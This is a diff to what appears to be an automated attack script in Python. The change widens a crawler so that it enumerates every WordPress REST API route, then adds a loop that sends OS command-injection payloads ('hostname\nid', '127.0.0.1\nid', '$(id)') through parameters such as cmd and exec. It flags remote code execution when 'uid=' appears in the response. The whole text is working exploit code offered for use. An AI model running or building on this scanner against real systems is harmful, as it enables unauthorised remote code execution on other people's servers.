@@ -115,13 +115,14 @@ async def crawl(target: str, port: int) -> dict:
                     st2, body2, _ = await fetch(target, port, f'/index.php?rest_route=/{ns}')
                     if st2 == 200:
                         live[f'/rest:{ns}'] = {'status': st2, 'body': body2[:500], 'size': len(body2)}
+                        # Extract ALL route paths from the namespace
                         for route in re.findall(r'"(/[^"]+)"', body2):
-                            if any(w in route for w in ['diagnostic', 'backup', 'config', 'debug', 'health', 'exec']):
+                            if route.startswith(f'/{ns}'):
                                 st3, body3, rce3 = await fetch(target, port, f'/index.php?rest_route={route}')
-                                if st3 == 200:
-                                    live[f'/rest_api:{route}'] = {'status': st3, 'body': body3[:500], 'size': len(body3)}
+                                if st3 == 200 and len(body3) > 10:
+                                    live[f'/api:{route}'] = {'status': st3, 'body': body3[:500], 'size': len(body3)}
                                     if rce3:
-                                        live[f'/rest_api:{route}']['rce'] = True
+                                        live[f'/api:{route}']['rce'] = True
             except:
                 pass
 
@@ -282,6 +283,21 @@ async def autonomous_attack(target: str, port: int) -> dict:
                 return result
 
     # 3c: CMDi with newline/encoding on all endpoints
+    # Also try REST API endpoints with the ?rest_route= format
+    api_paths = [p for p in live if '/api:' in p or '/rest' in p]
+    for api_path in api_paths:
+        # Extract the REST route from the key
+        route = api_path.split(':', 1)[1] if ':' in api_path else api_path
+        for param in ['check', 'cmd', 'target', 'host', 'command', 'exec']:
+            for payload in ['hostname\nid', 'uptime\nid', '127.0.0.1\nid']:
+                url = f'/index.php?rest_route={route}&{param}={urllib.parse.quote(payload)}'
+                st, body, rce = await fetch(target, port, url)
+                if rce or 'uid=' in body:
+                    log(f'🔥 REST API CMDi RCE! {route} via {param}', '91')
+                    result.update({'success': True, 'chain': f'rest_api_cmdi({route}?{param}=)',
+                                  'duration': time.time() - start})
+                    return result
+
     for path in live:
         for param in ['target', 'host', 'cmd', 'c', 'exec', 'action', 'q']:
             for payload in ['127.0.0.1\nid', '127.0.0.1%0aid', '$(id)', '`id`']:
